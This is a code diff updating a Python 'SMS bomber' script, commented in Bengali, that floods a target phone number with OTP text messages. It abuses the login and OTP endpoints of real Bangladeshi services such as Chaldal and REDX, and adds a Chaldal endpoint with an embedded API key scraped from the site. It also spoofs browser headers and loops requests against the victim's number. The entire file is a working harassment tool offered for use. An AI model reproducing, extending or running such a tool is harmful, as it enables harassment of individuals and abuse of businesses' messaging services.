@@ -8,7 +8,7 @@ def clear():
 def main():
     clear()
     print("========================================")
-    print("      BD ULTIMATE SMS BOMBER v3.0       ")
+    print("      BD ULTIMATE SMS BOMBER v4.0       ")
     print("========================================")
     
     # ইউজার ইনপুট
@@ -16,38 +16,31 @@ def main():
     try:
         limit = int(input("How many SMS to send?: "))
     except ValueError:
-        limit = 5
+        limit = 2
 
-    # নাম্বার ফরম্যাট ঠিক করা (৮৮ সহ এবং ছাড়া)
+    # নাম্বার ফরম্যাট ঠিক করা
     redx_target = "88" + target if not target.startswith("88") else target
     clean_target = target if not target.startswith("88") else target[2:]
 
-    # আপডেট করা কার্যকর এপিআই লিস্ট
+    # আপনার ইনস্পেক্ট করা নতুন চালডাল এপিআই সহ লিস্ট
     api_list = [
+        {
+            "name": "Chaldal New",
+            "method": "POST",
+            "url": "https://chaldal.com/yolk/api-v4/Auth/RequestOtpVerificationWithApiKey?apiKey=0cAFcWeA7DXgfDnqfebh6bRwtZbO6ow2BEUGlFowlgw13RashprLXUz0y7BDEdkpebwpy3lr8TGkMZ_UnyERC74Pi0yu7",
+            "data": {"phoneNumber": target, "otpType": 1} # স্ক্রিনশটের ডাটা অনুযায়ী
+        },
         {
             "name": "REDX",
             "method": "GET",
-            "url": f"https://api.redx.com.bd/v4/redx/does-user-exist?phoneNumber={redx_target}",
-            "data": None
-        },
-        {
-            "name": "Chaldal",
-            "method": "POST",
-            "url": "https://chaldal.com/api/customer/SendLoginOtp",
-            "data": {"phoneNumber": clean_target}
-        },
-        {
-            "name": "Shikho",
-            "method": "POST",
-            "url": "https://api.shikho.com/v1/auth/send-otp",
-            "data": {"phone": clean_target, "type": "login"}
+            "url": f"https://api.redx.com.bd/v4/redx/does-user-exist?phoneNumber={redx_target}"
         }
     ]
 
     headers = {
-        "User-Agent": "Mozilla/5.0 (Linux; Android 11) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.210 Mobile Safari/537.36",
+        "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Mobile Safari/537.36",
         "Content-Type": "application/json",
-        "Referer": "https://redx.com.bd/"
+        "Referer": "https://chaldal.com/"
     }
 
     print(f"\nBombing started on: {target} | Limit: {limit}\n")
@@ -58,25 +51,23 @@ def main():
             if sent >= limit: break
             
             try:
-                if api["method"] == "POST":
-                    response = requests.post(api["url"], json=api["data"], headers=headers, timeout=10)
+                if api.get("method") == "POST":
+                    response = requests.post(api["url"], json=api["data"], headers=headers, timeout=15)
                 else:
-                    response = requests.get(api["url"], headers=headers, timeout=10)
+                    response = requests.get(api["url"], headers=headers, timeout=15)
 
-                # সাকসেস চেক করা
                 if response.status_code == 200:
                     sent += 1
                     print(f"[{sent}] SMS Sent via {api['name']} - Success!")
                 else:
                     print(f"Failed via {api['name']} - Status: {response.status_code}")
             
-            except:
-                print(f"Error connecting to {api['name']}")
+            except Exception as e:
+                print(f"Connection Error at {api['name']}")
 
-            # সার্ভার ব্লক এড়াতে ৩ সেকেন্ড বিরতি
-            time.sleep(3)
+            time.sleep(3) # ৩ সেকেন্ড বিরতি
 
-    print("\n--- Process Completed! ---")
+    print("\n--- Done ---")
 
 if __name__ == "__main__":
     main()
